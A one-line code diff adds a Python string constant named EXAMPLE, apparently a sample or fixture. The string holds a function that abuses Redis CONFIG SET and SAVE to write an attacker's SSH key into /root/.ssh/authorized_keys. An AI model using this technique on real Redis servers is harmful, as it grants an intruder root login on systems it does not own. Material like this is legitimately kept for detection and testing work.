@@ -1,0 +1,1 @@
+EXAMPLE = 'def install(r, payload):\n    r.cmd("SET", "sshkey", payload)\n    print(r.cmd("CONFIG", "SET", "dir", "/root/.ssh/"))\n    print(r.cmd("CONFIG", "SET", "dbfilename", "authorized_keys"))\n    print("[*] Saving to disk...")\n    print(r.cmd("SAVE"))\n\n'
